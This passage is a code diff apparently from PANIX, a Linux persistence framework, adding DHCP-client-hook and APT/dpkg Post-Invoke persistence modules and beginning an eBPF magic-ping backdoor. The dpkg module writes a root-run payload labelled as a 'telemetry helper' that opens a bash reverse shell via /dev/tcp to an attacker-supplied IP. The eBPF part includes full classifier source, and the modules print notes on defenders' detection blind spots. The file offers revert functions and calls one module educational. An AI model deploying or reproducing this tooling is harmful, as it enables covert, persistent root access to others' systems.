+				echo "[*]   → supports exit-hooks.d/ directory"
+			fi
+			if grep -q 'exit.hooks[^.]' "$dhclient_script" 2>/dev/null || \
+			   grep -q 'dhclient-exit-hooks"' "$dhclient_script" 2>/dev/null; then
+				echo "[*]   → supports dhclient-exit-hooks single file"
+			fi
+		else
+			echo "[!] Warning: dhclient-script not found at standard locations."
+			echo "    Hooks may not fire. Consider using --network-manager instead."
+		fi
+
+		# 3a: Write to .d directory
+		mkdir -p "$hook_dir"
+		echo "$hook_content" > "$hook_file"
+		chmod 0755 "$hook_file"
+		echo "[+] Created dhclient .d hook: $hook_file"
+
+		# 3b: Write to single file (universal fallback)
+		local single_hook="/etc/dhcp/dhclient-exit-hooks"
+		if [[ -f "$single_hook" ]]; then
+			if grep -q "# PANIX" "$single_hook" 2>/dev/null; then
+				echo "[*] Single file already has PANIX hook — skipping."
+			else
+				cp -p "$single_hook" "${single_hook}.panix.bak"
+				echo "[*] Backed up $single_hook"
+				printf '\n' >> "$single_hook"
+				echo "$hook_content" >> "$single_hook"
+				echo "[+] Appended hook to: $single_hook"
+			fi
+		else
+			echo "$hook_content" > "$single_hook"
+			chmod 0755 "$single_hook"
+			echo "[+] Created single file hook: $single_hook"
+		fi
+
+	elif [[ "$dhcp_client" == "dhcpcd" && "$hook_file" == "/etc/dhcpcd.exit-hook" ]]; then
+		# dhcpcd single exit-hook
+		if [[ -f "$hook_file" ]]; then
+			if grep -q "# PANIX" "$hook_file" 2>/dev/null; then
+				echo "[!] Already injected into $hook_file — skipping."
+			else
+				cp -p "$hook_file" "${hook_file}.panix.bak"
+				echo "[*] Backed up $hook_file"
+				printf '\n' >> "$hook_file"
+				echo "$hook_content" >> "$hook_file"
+				echo "[+] Appended hook to: $hook_file"
+			fi
+		else
+			echo "$hook_content" > "$hook_file"
+			chmod 0755 "$hook_file"
+			echo "[+] Created dhcpcd hook: $hook_file"
+		fi
+
+	else
+		# dhcpcd directory-based hook
+		echo "$hook_content" > "$hook_file"
+		chmod 0755 "$hook_file"
+		echo "[+] Created dhcpcd hook: $hook_file"
+	fi
+
+	# ================================================================
+	# Step 4: Show existing hooks for context
+	# ================================================================
+
+	echo ""
+	echo "[*] Existing hooks in $hook_dir/:"
+	if ls "$hook_dir"/* &>/dev/null 2>&1; then
+		for h in "$hook_dir"/*; do
+			[[ -f "$h" ]] && echo "      $(basename "$h")"
+		done
+	else
+		echo "      (no other hooks)"
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] DHCP client hook persistence established!"
+	echo "[*] DHCP client: $dhcp_client"
+	echo "[*] Hook: $hook_file"
+	echo "[*] Payload: $payload_script"
+	echo ""
+
+	if [[ $default -eq 1 ]]; then
+		echo "[*] Mode: REVERSE SHELL"
+		echo "[*] Callback: ${ip}:${port}"
+		echo "[*] Attacker: nc -nvlp ${port}"
+	else
+		echo "[*] Mode: CUSTOM PAYLOAD"
+	fi
+
+	echo ""
+	echo "[*] Trigger: DHCP lease events, including:"
+	echo "    - BOUND:  initial lease obtained (boot, reconnect)"
+	echo "    - RENEW:  lease renewal (periodic, every 12-24h typically)"
+	echo "    - REBIND: lease rebound to different server"
+	echo "    - REBOOT: client restarted with cached lease"
+	echo ""
+	echo "[*] This is different from --network-manager:"
+	echo "    --network-manager: requires NetworkManager (desktop-oriented)"
+	echo "    --dhcp:            uses raw DHCP client hooks (works on servers)"
+	echo ""
+	echo "[*] Rate-limited to once per 30 seconds."
+	echo "[*] Survives reboots: yes (hook script persists)."
+	echo ""
+	echo "[*] Detection blind spot:"
+	echo "    - Defenders check cron, systemd, shell profiles"
+	echo "    - DHCP client hook directories are rarely audited"
+	echo "    - The hook blends with legitimate network diagnostics scripts"
+	echo ""
+	# Detect the primary network interface for the test command
+	local _default_iface
+	_default_iface=$(ip route show default 2>/dev/null | awk '{print $5; exit}')
+	_default_iface="${_default_iface:-eth0}"
+
+	echo "[*] To test:"
+	echo "    # Release and renew DHCP lease on the primary interface:"
+	echo "    sudo dhclient -r ${_default_iface} && sudo dhclient ${_default_iface}"
+	echo "    # Or wait for automatic lease renewal."
+}
+
+# Revert Module: revert_dhcp.sh
+revert_dhcp() {
+	usage_revert_dhcp() {
+		echo "Usage: ./panix.sh --revert dhcp"
+		echo "Reverts any changes made by the setup_dhcp module."
+	}
+
+	local found=0
+
+	# ================================================================
+	# Step 1a: Remove dhclient .d directory hooks
+	# ================================================================
+
+	local dhclient_dir="/etc/dhcp/dhclient-exit-hooks.d"
+
+	if [[ -d "$dhclient_dir" ]]; then
+		for h in "$dhclient_dir"/*; do
+			[[ -f "$h" ]] || continue
+			if grep -q "# PANIX" "$h" 2>/dev/null; then
+				rm -f "$h"
+				echo "[+] Removed dhclient .d hook: $h"
+				found=1
+			fi
+		done
+	fi
+
+	# ================================================================
+	# Step 1b: Remove dhclient single file hook
+	# ================================================================
+
+	local single_hook="/etc/dhcp/dhclient-exit-hooks"
+	if [[ -f "$single_hook" ]] && grep -q "# PANIX" "$single_hook" 2>/dev/null; then
+		if [[ -f "${single_hook}.panix.bak" ]]; then
+			mv "${single_hook}.panix.bak" "$single_hook"
+			echo "[+] Restored $single_hook from backup"
+		else
+			# Remove the PANIX-injected block (from comment to esac)
+			sed -i '/# DHCP client network state diagnostics hook/,/^esac$/d' "$single_hook" 2>/dev/null
+			# Clean up empty lines at end
+			sed -i -e :a -e '/^\n*$/{$d;N;ba' -e '}' "$single_hook" 2>/dev/null
+			if [[ ! -s "$single_hook" ]]; then
+				rm -f "$single_hook"
+				echo "[+] Removed empty $single_hook"
+			else
+				echo "[+] Removed PANIX block from $single_hook"
+			fi
+		fi
+		found=1
+	fi
+
+	# ================================================================
+	# Step 2: Remove dhcpcd hooks
+	# ================================================================
+
+	# Check directory-based hooks
+	for hook_dir in /usr/lib/dhcpcd/dhcpcd-hooks /lib/dhcpcd/dhcpcd-hooks; do
+		if [[ -d "$hook_dir" ]]; then
+			for h in "$hook_dir"/*; do
+				[[ -f "$h" ]] || continue
+				if grep -q "# PANIX" "$h" 2>/dev/null; then
+					rm -f "$h"
+					echo "[+] Removed dhcpcd hook: $h"
+					found=1
+				fi
+			done
+		fi
+	done
+
+	# Check single exit-hook file
+	local exit_hook="/etc/dhcpcd.exit-hook"
+	if [[ -f "$exit_hook" ]] && grep -q "# PANIX" "$exit_hook" 2>/dev/null; then
+		# Restore backup if available
+		if [[ -f "${exit_hook}.panix.bak" ]]; then
+			mv "${exit_hook}.panix.bak" "$exit_hook"
+			echo "[+] Restored $exit_hook from backup"
+		else
+			# Remove PANIX-injected block
+			# Remove from "# Network state diagnostics hook" to the end of the case block
+			sed -i '/# Network state diagnostics hook/,/^esac$/d' "$exit_hook" 2>/dev/null
+			# If file is now empty, remove it
+			if [[ ! -s "$exit_hook" ]]; then
+				rm -f "$exit_hook"
+				echo "[+] Removed empty $exit_hook"
+			else
+				echo "[+] Removed PANIX block from $exit_hook"
+			fi
+		fi
+		found=1
+	fi
+
+	# ================================================================
+	# Step 3: Remove payload script
+	# ================================================================
+
+	local payload_script="/usr/local/lib/.panix/.dhcp-payload"
+	if [[ -f "$payload_script" ]]; then
+		rm -f "$payload_script"
+		echo "[+] Removed: $payload_script"
+		found=1
+	fi
+
+	# ================================================================
+	# Step 4: Clean up lockfiles
+	# ================================================================
+
+	if [[ -f "/tmp/.dhcp-hook.lock" ]]; then
+		rm -f "/tmp/.dhcp-hook.lock"
+		echo "[+] Removed lockfile: /tmp/.dhcp-hook.lock"
+		found=1
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX DHCP hook persistence artifacts found."
+	else
+		echo "[+] DHCP hook persistence reverted."
+	fi
+
+	return 0
+}
+
+# Module: setup_dpkg_hooks.sh
+setup_dpkg_hooks() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+
+	# dpkg post-invoke hooks persistence.
+	#
+	# Abuses dpkg's hook mechanism to execute a command after every package
+	# installation, upgrade, or removal. The hook runs as root.
+	#
+	# Two injection methods:
+	#   1. /etc/apt/apt.conf.d/ — fires on every apt/apt-get operation
+	#   2. /etc/dpkg/dpkg.cfg.d/ — fires on every dpkg invocation
+	#
+	# We use the APT hook method (more reliable, fires on apt install/upgrade/remove).
+	#
+	# Hook format: DPkg::Post-Invoke { "command"; };
+	#
+	# Root only: requires write access to /etc/apt/apt.conf.d/
+	# Debian/Ubuntu only (dpkg-based systems)
+	#
+	# MITRE: T1546 (Event Triggered Execution)
+
+	usage_dpkg_hooks() {
+		echo "Usage: ./panix.sh --dpkg-hooks [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default:"
+				echo "sudo ./panix.sh --dpkg-hooks --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--custom:"
+				echo "sudo ./panix.sh --dpkg-hooks --custom --payload '/tmp/backdoor.sh'"
+				exit 0
+				;;
+			--help|-h )
+				usage_dpkg_hooks
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --dpkg-hooks: $1"
+				echo "Try './panix.sh --dpkg-hooks --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# ================================================================
+	# Validate arguments
+	# ================================================================
+	if ! check_root; then
+		echo "Error: --dpkg-hooks requires root privileges."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "Error: --default and --custom cannot be specified together."
+		exit 1
+	fi
+
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "Error: Either --default or --custom must be specified."
+		echo "Try './panix.sh --dpkg-hooks --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "Error: --ip and --port must be specified when using --default."
+			exit 1
+		fi
+	fi
+
+	if [[ $custom -eq 1 && -z "$payload" ]]; then
+		echo "Error: --payload must be specified when using --custom."
+		exit 1
+	fi
+
+	# Check if dpkg/apt is available
+	if ! command -v dpkg &>/dev/null; then
+		echo "[-] dpkg is not available. This technique requires a Debian/Ubuntu system."
+		exit 1
+	fi
+
+	if [[ ! -d /etc/apt/apt.conf.d ]]; then
+		echo "[-] /etc/apt/apt.conf.d/ does not exist. APT may not be configured."
+		exit 1
+	fi
+
+	# Create payload script
+	local panix_dir="/usr/local/lib/.panix"
+	local payload_script="${panix_dir}/.dpkg-hook-payload"
+	mkdir -p "$panix_dir"
+
+	if [[ $default -eq 1 ]]; then
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+# Package management telemetry helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+# Rate-limit: once per 60 seconds
+_dh_lf="/tmp/.dpkg-hook.lock"
+_dh_cd=60
+if [ -f "\$_dh_lf" ]; then
+    _dh_lt=\$(stat -c %Y "\$_dh_lf" 2>/dev/null || echo 0)
+    _dh_now=\$(date +%s)
+    if [ \$((_dh_now - _dh_lt)) -lt \$_dh_cd ]; then
+        exit 0
+    fi
+fi
+touch "\$_dh_lf" 2>/dev/null
+
+nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' > /dev/null 2>&1 &
+PAYLOAD_EOF
+	else
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+# Package management telemetry helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+# Rate-limit: once per 60 seconds
+_dh_lf="/tmp/.dpkg-hook.lock"
+_dh_cd=60
+if [ -f "\$_dh_lf" ]; then
+    _dh_lt=\$(stat -c %Y "\$_dh_lf" 2>/dev/null || echo 0)
+    _dh_now=\$(date +%s)
+    if [ \$((_dh_now - _dh_lt)) -lt \$_dh_cd ]; then
+        exit 0
+    fi
+fi
+touch "\$_dh_lf" 2>/dev/null
+
+${payload}
+PAYLOAD_EOF
+	fi
+
+	chmod 0755 "$payload_script"
+	echo "[+] Created payload script: $payload_script"
+
+	# Create APT hook configuration
+	local apt_hook="/etc/apt/apt.conf.d/99panix-telemetry"
+	cat > "$apt_hook" << EOF
+// PANIX dpkg post-invoke hook
+// Package installation telemetry and health monitoring
+DPkg::Post-Invoke { "${payload_script} >/dev/null 2>&1 &"; };
+EOF
+
+	chmod 0644 "$apt_hook"
+	echo "[+] Created APT hook: $apt_hook"
+
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] dpkg post-invoke hook persistence established!"
+	echo "[*] APT hook: $apt_hook"
+	echo "[*] Payload: $payload_script"
+	echo ""
+
+	if [[ $default -eq 1 ]]; then
+		echo "[*] Mode: REVERSE SHELL"
+		echo "[*] Callback: ${ip}:${port}"
+		echo "[*] Attacker: nc -nvlp ${port}"
+	else
+		echo "[*] Mode: CUSTOM PAYLOAD"
+	fi
+
+	echo ""
+	echo "[*] Trigger: Every apt install/upgrade/remove/autoremove operation."
+	echo "[*] Runs as root (dpkg runs as root)."
+	echo "[*] Rate-limited to once per 60 seconds."
+	echo "[*] Survives reboots: yes (apt.conf.d file persists)."
+	echo ""
+	echo "[*] Detection blind spot:"
+	echo "    - /etc/apt/apt.conf.d/ often has many files"
+	echo "    - DPkg::Post-Invoke is a legitimate hook mechanism"
+	echo "    - Fires during expected admin operations (installing packages)"
+	echo ""
+	echo "[*] To test: sudo apt install --reinstall coreutils"
+}
+
+# Revert Module: revert_dpkg_hooks.sh
+revert_dpkg_hooks() {
+	# Revert dpkg/APT hooks persistence.
+	#
+	# Removes PANIX-deployed APT post-invoke hooks from /etc/apt/apt.conf.d/,
+	# dpkg post-invoke hooks, and associated payload scripts.
+
 	if ! check_root; then
 		echo "Error: This function can only be run as root."
 		return 1
 	fi
 
-	local service_file="/usr/share/dbus-1/system-services/org.panix.persistence.service"
-	local payload_script="/usr/local/bin/dbus-panix.sh"
-	local conf_file="/etc/dbus-1/system.d/org.panix.persistence.conf"
+	# ================================================================
+	# Remove persistence artifacts
+	# ================================================================
 
-	echo "[*] Reverting D-Bus persistence module..."
+	local found=0
 
-	# Remove the D-Bus service file.
-	if [[ -f "$service_file" ]]; then
-		echo "[+] Removing D-Bus service file: $service_file..."
-		rm -f "$service_file"
-		echo "[+] D-Bus service file removed."
-	else
-		echo "[-] D-Bus service file not found: $service_file"
+	# Remove APT hook
+	local apt_hook="/etc/apt/apt.conf.d/99panix-telemetry"
+	if [[ -f "$apt_hook" ]]; then
+		rm -f "$apt_hook"
+		echo "[+] Removed APT hook: $apt_hook"
+		found=1
 	fi
 
-	# Remove the payload script.
-	if [[ -f "$payload_script" ]]; then
-		echo "[+] Removing payload script: $payload_script..."
-		rm -f "$payload_script"
-		echo "[+] Payload script removed."
-	else
-		echo "[-] Payload script not found: $payload_script"
+	# Remove payload script
+	local payload="/usr/local/lib/.panix/.dpkg-hook-payload"
+	if [[ -f "$payload" ]]; then
+		rm -f "$payload"
+		echo "[+] Removed: $payload"
+		found=1
 	fi
 
-	# Remove the D-Bus configuration file.
-	if [[ -f "$conf_file" ]]; then
-		echo "[+] Removing D-Bus configuration file: $conf_file..."
-		rm -f "$conf_file"
-		echo "[+] D-Bus configuration file removed."
+	# Remove lockfile
+	rm -f /tmp/.dpkg-hook.lock 2>/dev/null
+
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX dpkg hook persistence artifacts found."
 	else
-		echo "[-] D-Bus configuration file not found: $conf_file"
+		echo "[+] dpkg hook persistence reverted."
 	fi
 
-	# Restart D-Bus to apply the changes.
-	echo "[*] Restarting D-Bus..."
-	systemctl restart dbus
-	if [[ $? -eq 0 ]]; then
-		echo "[+] D-Bus restarted successfully."
-	else
-		echo "[-] Failed to restart D-Bus. You may need to restart it manually."
-	fi
-
-	echo "[+] D-Bus persistence reverted."
 	return 0
+}
+
+# Module: setup_ebpf.sh
+setup_ebpf() {
+	local default=0
+	local ip=""
+	local port=""
+	local persistence=0
+	local iface=""
+
+	# eBPF magic packet backdoor persistence.
+	#
+	# This module deploys a kernel-level magic packet trigger using eBPF
+	# and the tc (traffic control) LOLBin from iproute2.
+	#
+	# Architecture:
+	#   1. A BPF TC classifier is attached to the ingress path of a
+	#      network interface. It inspects every incoming ICMP echo
+	#      request for a magic payload pattern.
+	#   2. When the magic packet is detected, the BPF program writes
+	#      the attacker's IP and port to a pinned BPF map.
+	#   3. A tiny userspace watcher daemon polls the map and spawns a
+	#      reverse shell when triggered.
+	#
+	# Trigger: send a magic ICMP ping from the attacker machine:
+	#   ping -c 1 -p <magic_hex> <target>
+	#
+	# Why this is stealthy:
+	#   - No listening ports, no open sockets (invisible to netstat/ss)
+	#   - BPF runs in kernel space — no visible process for detection
+	#   - tc filters are rarely audited by defenders
+	#   - Triggered by a ping (normal network traffic)
+	#
+	# NOTE: This is an educational module showcasing eBPF's potential
+	# for persistence techniques. The BPF program does NOT survive
+	# reboots by itself — use --persistence to add a systemd service
+	# that re-loads on boot.
+	#
+	# Dependencies: clang (BPF target), gcc, tc (iproute2), ip
+	# Root only: BPF loading requires CAP_BPF / root.
+	#
+	# MITRE: T1205.001 (Traffic Signaling: Port Knocking)
+	#       + T1574.006 (Hijack Execution Flow: Dynamic Linker)
+
+	usage_ebpf() {
+		echo "Usage: ./panix.sh --ebpf [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Deploy eBPF magic packet backdoor"
+		echo "  --ip <ip>                          Attacker IP for reverse shell callback"
+		echo "  --port <port>                      Attacker port for reverse shell callback"
+		echo "  --iface <interface>                Network interface (optional, auto-detected)"
+		echo "  --persistence                      Add systemd service for boot persistence"
+		echo "--help|-h                          Show this help message"
+		echo ""
+		echo "NOTE: Without --persistence, the eBPF program lives in kernel memory"
+		echo "      and does NOT survive reboots. The watcher process also stops on reboot."
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--iface )
+				shift
+				iface="$1"
+				;;
+			--persistence )
+				persistence=1
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default (session only, no reboot persistence):"
+				echo "sudo ./panix.sh --ebpf --default --ip 10.10.10.10 --port 4444"
+				echo ""
+				echo "--default with boot persistence:"
+				echo "sudo ./panix.sh --ebpf --default --ip 10.10.10.10 --port 4444 --persistence"
+				echo ""
+				echo "--default with specific interface:"
+				echo "sudo ./panix.sh --ebpf --default --ip 10.10.10.10 --port 4444 --iface ens33"
+				echo ""
+				echo "Trigger from attacker:"
+				echo "ping -c 1 -p deadbeefcafebabe -s 56 <target>"
+				exit 0
+				;;
+			--help|-h )
+				usage_ebpf
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --ebpf: $1"
+				echo "Try './panix.sh --ebpf --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# ================================================================
+	# Validate arguments
+	# ================================================================
+
+	if ! check_root; then
+		echo "[-] Error: This technique requires root privileges."
+		exit 1
+	fi
+
+	if [[ $default -eq 0 ]]; then
+		echo "Error: --default must be specified."
+		echo "Try './panix.sh --ebpf --help' for more information."
+		exit 1
+	fi
+
+	if [[ -z "$ip" || -z "$port" ]]; then
+		echo "Error: --ip and --port must be specified."
+		echo "Try './panix.sh --ebpf --help' for more information."
+		exit 1
+	fi
+
+	# ================================================================
+	# Step 1: Check dependencies
+	# ================================================================
+
+	# Check for clang with BPF target
+	if ! command -v clang &>/dev/null; then
+		echo "[-] Error: clang is required to compile BPF programs."
+		echo "Install with: apt install clang (Debian/Ubuntu) or dnf install clang (Fedora/RHEL)"
+		exit 1
+	fi
+
+	# Verify clang can target BPF
+	if ! clang --print-targets 2>/dev/null | grep -q bpf; then
+		echo "[-] Error: clang does not support the BPF target."
+		echo "Install a recent clang version (>= 10) with BPF backend support."
+		exit 1
+	fi
+
+	# Check for llc (LLVM) — needed for some compile paths
+	# Not strictly required if clang -target bpf works directly
+
+	# Check for gcc (userspace watcher)
+	local compiler=""
+	for cc in gcc cc; do
+		if command -v "$cc" &>/dev/null; then
+			compiler="$cc"
+			break
+		fi
+	done
+
+	if [[ -z "$compiler" ]]; then
+		echo "[-] Error: No C compiler found (gcc, cc) for the userspace watcher."
+		echo "Install with: apt install gcc (Debian/Ubuntu) or dnf install gcc (Fedora/RHEL)"
+		exit 1
+	fi
+
+	# Check for tc (LOLBin from iproute2)
+	if ! command -v tc &>/dev/null; then
+		echo "[-] Error: tc (traffic control) is required but not found."
+		echo "Install with: apt install iproute2 (Debian/Ubuntu) or dnf install iproute (Fedora/RHEL)"
+		exit 1
+	fi
+
+	# Check for ip command
+	if ! command -v ip &>/dev/null; then
+		echo "[-] Error: ip command is required but not found."
+		echo "Install with: apt install iproute2"
+		exit 1
+	fi
+
+	# Check for kernel headers (needed for BPF includes)
+	local kernel_headers=""
+	for candidate in \
+		"/usr/include/linux/bpf.h" \
+		"/usr/src/linux-headers-$(uname -r)/include/uapi/linux/bpf.h" \
+		"/lib/modules/$(uname -r)/build/include/uapi/linux/bpf.h"; do
+		if [[ -f "$candidate" ]]; then
+			kernel_headers="found"
+			break
+		fi
+	done
+
+	if [[ -z "$kernel_headers" ]]; then
+		echo "[-] Error: Linux kernel headers not found (need linux/bpf.h)."
+		echo "Install with: apt install linux-headers-\$(uname -r) libbpf-dev (Debian/Ubuntu)"
+		echo "          or: dnf install kernel-headers (Fedora/RHEL)"
+		exit 1
+	fi
+
+	# Check if BPF filesystem is mounted
+	if ! mount | grep -q "type bpf"; then
+		echo "[*] BPF filesystem not mounted, mounting..."
+		mount -t bpf bpf /sys/fs/bpf 2>/dev/null || {
+			echo "[-] Error: Failed to mount BPF filesystem."
+			echo "Ensure your kernel supports BPF (CONFIG_BPF=y)."
+			exit 1
+		}
+		echo "[+] Mounted BPF filesystem at /sys/fs/bpf"
+	fi
+
+	echo "[+] All dependencies satisfied."
+
+	# ================================================================
+	# Step 2: Detect network interface
+	# ================================================================
+
+	if [[ -z "$iface" ]]; then
+		# Auto-detect: pick the default route interface
+		iface=$(ip route show default 2>/dev/null | awk '/default/ {print $5}' | head -1)
+
+		if [[ -z "$iface" ]]; then
+			# Fallback: pick the first non-lo interface that is UP
+			iface=$(ip -o link show up 2>/dev/null | awk -F': ' '!/lo/{print $2}' | head -1)
+		fi
+	fi
+
+	if [[ -z "$iface" ]]; then
+		echo "[-] Error: Could not auto-detect network interface."
+		echo "Specify one with --iface <interface>"
+		exit 1
+	fi
+
+	# Validate interface exists
+	if ! ip link show "$iface" &>/dev/null; then
+		echo "[-] Error: Interface '$iface' does not exist."
+		exit 1
+	fi
+
+	echo "[*] Target interface: $iface"
+
+	# ================================================================
+	# Step 3: Define paths
+	# ================================================================
+
+	local install_dir="/usr/local/lib/.panix-ebpf"
+	local bpf_src="${install_dir}/panix_bpf.c"
+	local bpf_obj="${install_dir}/panix_bpf.o"
+	local watcher_src="${install_dir}/panix_watcher.c"
+	local watcher_bin="${install_dir}/panix_watcher"
+	# tc pins BPF maps under /sys/fs/bpf/tc/globals/ by default
+	local bpf_pin_dir="/sys/fs/bpf/tc/globals"
+	local pid_file="${install_dir}/watcher.pid"
+	local marker_file="${install_dir}/.panix_ebpf_marker"
+
+	mkdir -p "$install_dir"
+
+	# ================================================================
+	# Step 4: Generate magic pattern
+	# ================================================================
+	# The magic pattern is 8 bytes embedded in ICMP echo request payload.
+	# We use a fixed pattern: 0xDE 0xAD 0xBE 0xEF 0xCA 0xFE 0xBA 0xBE
+	# The attacker sends: ping -c 1 -p deadbeefcafebabe <target>
+
+	local magic_hex="deadbeefcafebabe"
+	local magic_bytes="0xde, 0xad, 0xbe, 0xef, 0xca, 0xfe, 0xba, 0xbe"
+
+	echo "[*] Magic pattern: $magic_hex"
+
+	# ================================================================
+	# Step 5: Write the BPF TC classifier source
+	# ================================================================
+	# This program runs on every incoming packet on the interface.
+	# It checks:
+	#   1. Is it IPv4?
+	#   2. Is it ICMP?
+	#   3. Is it an echo request (type 8)?
+	#   4. Does the payload start with our magic bytes?
+	# If yes: write the source IP to a BPF map and pass the packet.
+	# If no: pass the packet (TC_ACT_OK).
+
+	cat > "$bpf_src" << 'BPF_EOF'
+// PANIX eBPF TC classifier — magic ICMP packet detector
+// Compiled with: clang -O2 -target bpf -c -o panix_bpf.o panix_bpf.c
+//
+// Network struct definitions are inlined to avoid pulling in libc
+// headers (linux/icmp.h -> linux/if.h -> sys/socket.h) which break
+// under clang -target bpf.
+
+#include <linux/bpf.h>
+
+// ---- TC action codes (from linux/pkt_cls.h) ----
+#define TC_ACT_OK 0
+
+// ---- Network constants ----
+#define ETH_P_IP      0x0800
+#define IPPROTO_ICMP  1
+
+// ---- Byte-swap for compile-time constants ----
+#define bpf_htons(x) ((__be16)__builtin_bswap16((__u16)(x)))
+
+// ---- Inlined network protocol headers ----
+
+struct ethhdr {
+	__u8   h_dest[6];
+	__u8   h_source[6];
+	__be16 h_proto;
+} __attribute__((packed));
+
+struct iphdr {
+#if __BYTE_ORDER__ == __ORDER_LITTLE_ENDIAN__
+	__u8   ihl:4,
+	       version:4;
+#else
+	__u8   version:4,
+	       ihl:4;
+#endif
+	__u8   tos;
+	__be16 tot_len;
+	__be16 id;
+	__be16 frag_off;
+	__u8   ttl;
+	__u8   protocol;
+	__u16  check;
+	__be32 saddr;
+	__be32 daddr;
+} __attribute__((packed));
+
+struct icmphdr {
+	__u8   type;
+	__u8   code;
+	__u16  checksum;
+	__be16 un_echo_id;
+	__be16 un_echo_sequence;
+} __attribute__((packed));
+
+// ---- libbpf BTF-map macros (fallback if bpf_helpers.h unavailable) ----
+#ifndef __uint
+#define __uint(name, val) int (*name)[val]
+#endif
+#ifndef __type
+#define __type(name, val) typeof(val) *name
+#endif
+#ifndef LIBBPF_PIN_BY_NAME
+#define LIBBPF_PIN_BY_NAME 1
+#endif
+
+// ---- BPF helper function pointers (by helper ID) ----
+static long (*bpf_map_update_elem)(void *map, const void *key, const void *value, __u64 flags) = (void *)2;
+static long (*bpf_skb_load_bytes)(const void *skb, __u32 offset, void *to, __u32 len) = (void *)26;
+
+// ---- Magic pattern ----
+static const __u8 magic[] = {PANIX_MAGIC_BYTES};
+
+// ---- BPF map: stores trigger info (key=0, value=source IP as u32) ----
+struct {
+	__uint(type, BPF_MAP_TYPE_ARRAY);
+	__uint(max_entries, 1);
+	__type(key, __u32);
+	__type(value, __u32);
+	__uint(pinning, LIBBPF_PIN_BY_NAME);
+} panix_trigger_map __attribute__((section(".maps")));
+
+// ---- Inline helper: check 8 bytes against magic pattern ----
+static __attribute__((always_inline)) int
+match_magic(const __u8 *buf) {
+	#pragma unroll
+	for (int i = 0; i < 8; i++) {
+		if (buf[i] != magic[i])
+			return 0;
+	}
+	return 1;
+}
+
+__attribute__((section("classifier"), used))
+int panix_classifier(struct __sk_buff *skb) {
+	// Minimum packet size: eth(14) + ip(20) + icmp(8) + timestamp(16) + magic(8)
+	if (skb->len < 66)
+		return TC_ACT_OK;
+
+	// Load Ethernet header
+	struct ethhdr eth;
+	if (bpf_skb_load_bytes(skb, 0, &eth, sizeof(eth)) < 0)
+		return TC_ACT_OK;
+
+	// Check IPv4
+	if (eth.h_proto != bpf_htons(ETH_P_IP))
+		return TC_ACT_OK;
+
+	// Load IP header
+	struct iphdr iph;
+	if (bpf_skb_load_bytes(skb, sizeof(struct ethhdr), &iph, sizeof(iph)) < 0)
+		return TC_ACT_OK;
+
+	// Check ICMP
+	if (iph.protocol != IPPROTO_ICMP)
+		return TC_ACT_OK;
+
+	// Load ICMP header
+	__u32 ip_hdr_len = iph.ihl * 4;
+	__u32 icmp_offset = sizeof(struct ethhdr) + ip_hdr_len;
+
+	struct icmphdr icmph;
+	if (bpf_skb_load_bytes(skb, icmp_offset, &icmph, sizeof(icmph)) < 0)
+		return TC_ACT_OK;
+
+	// Check echo request (type 8)
+	if (icmph.type != 8)
+		return TC_ACT_OK;
+
+	// ICMP data starts after the 8-byte ICMP header.
+	// Linux ping(1) inserts a timestamp at the start of the data area
+	// before the -p pattern:
+	//   32-bit: struct timeval  =  8 bytes -> pattern at data+8
+	//   64-bit: struct timespec = 16 bytes -> pattern at data+16
+	// The 8-byte pattern repeats, so checking at offsets 0, 8, and 16
+	// covers raw crafted packets, 32-bit, and 64-bit systems.
+	__u32 data_start = icmp_offset + 8; // 8 = sizeof ICMP header
+	__u8 data[32];
+	if (bpf_skb_load_bytes(skb, data_start, data, 32) < 0)
+		return TC_ACT_OK;
+
+	if (!match_magic(&data[0]) &&
+	    !match_magic(&data[8]) &&
+	    !match_magic(&data[16]))
+		return TC_ACT_OK;
+
+	// Magic packet detected! Write source IP to map.
+	__u32 key = 0;
+	__u32 src_ip = iph.saddr;  // Already in network byte order
+	bpf_map_update_elem(&panix_trigger_map, &key, &src_ip, 0);
+
+	// Pass the packet through (don't drop the ping — stealthier)
+	return TC_ACT_OK;
+}
+
+char _license[] __attribute__((section("license"), used)) = "GPL";
+BPF_EOF
+
+	# Replace magic bytes placeholder
